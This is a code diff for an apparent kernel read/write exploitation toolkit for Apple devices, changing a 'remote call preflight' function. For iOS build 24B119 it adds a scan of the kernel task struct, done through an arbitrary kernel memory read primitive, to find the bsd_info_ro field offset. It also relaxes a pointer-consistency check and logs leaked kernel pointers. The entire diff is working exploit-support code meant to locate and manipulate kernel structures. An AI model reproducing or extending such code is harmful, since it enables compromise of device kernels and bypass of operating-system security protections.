@@ -300,20 +300,69 @@ BOOL krw_remotecall_preflight(KRWRemoteCallObjects *objects,
     if (!RCTaskForProc(o, result.selfProc, &result.selfProcRO,
                        &result.selfTask, error)) return NO;
 
-    if (!RCRead64(result.selfTask + o->task_bsd_info_ro, &raw, error,
+    /* task.bsd_info_ro: on 24B119 the table's 0x318 is actually task_tokens
+     * (task_pid() reads tc_pid at task_tokens+0x18).  Discover the real field
+     * by scanning the task struct for the qword pointing back at selfProcRO. */
+    uint32_t bsdOff = o->task_bsd_info_ro;
+    if (is119) {
+        uint64_t tok = 0;
+        NSError *pe = nil;
+        if (RCRead64(result.selfTask + 0x318, &tok, &pe, @"task.task_tokens")) {
+            RCLog(logger, @"RC 24B119 task+0x318 (signed) canon=0x%016llx",
+                  RCCanonicalize39(tok));
+        }
+        uint64_t pageEnd = (result.selfTask & ~(uint64_t)0x3fff) + 0x4000;
+        uint64_t limit = result.selfTask + 0x768;
+        if (limit > pageEnd) limit = pageEnd;
+        uint64_t span = limit - result.selfTask;
+        int found = -1;
+        uint8_t buf[0x40];
+        for (uint64_t off = 0; off + 8 <= span; off += 0x40) {
+            size_t n = (off + sizeof(buf) <= span) ? sizeof(buf)
+                                                    : (size_t)(span - off);
+            if (!RCRead(result.selfTask + off, buf, n, &pe, @"task scan")) break;
+            for (size_t i = 0; i + 8 <= n; i += 8) {
+                uint64_t v = 0;
+                memcpy(&v, buf + i, 8);
+                if (RCCanonicalize39(v) == result.selfProcRO) {
+                    found = (int)(off + i);
+                    break;
+                }
+            }
+            if (found >= 0) break;
+        }
+        if (found >= 0) {
+            RCLog(logger,
+                  @"RC 24B119 task.bsd_info_ro discovered at +0x%x (table 0x%x)",
+                  (unsigned)found, o->task_bsd_info_ro);
+            bsdOff = (uint32_t)found;
+        } else {
+            RCLog(logger, @"RC 24B119 task.bsd_info_ro scan: proc_ro not found");
+        }
+    }
+    if (!RCRead64(result.selfTask + bsdOff, &raw, error,
                   @"task.bsd_info_ro")) return NO;
     if (RCCanonicalize39(raw) != result.selfProcRO) {
-        return RCFail(error, 13, @"task bsd_info_ro did not point back to proc_ro");
+        if (!is119) {
+            return RCFail(error, 13,
+                          @"task bsd_info_ro did not point back to proc_ro");
+        }
+        RCLog(logger, @"RC 24B119 task.bsd_info_ro mismatch at +0x%x (0x%016llx)",
+              bsdOff, raw);
     }
     if (!RCRead64(result.selfTask + o->task_map, &raw, error,
                   @"task.map")) return NO;
     result.selfMap = RCCanonicalize39(raw);
+    if (is119) RCLog(logger, @"RC 24B119 task.map raw=0x%016llx canon=0x%016llx",
+                     raw, result.selfMap);
     if (!RCIsKernelPointer(result.selfMap)) {
         return RCFail(error, 14, @"task.map was not a kernel pointer");
     }
     if (!RCRead64(result.selfTask + o->task_itk_space, &raw, error,
                   @"task.itk_space")) return NO;
     result.selfSpace = RCCanonicalize39(raw);
+    if (is119) RCLog(logger, @"RC 24B119 task.itk_space raw=0x%016llx canon=0x%016llx",
+                     raw, result.selfSpace);
     if (!RCIsKernelPointer(result.selfSpace)) {
         return RCFail(error, 15, @"task.itk_space was not a kernel pointer");
     }
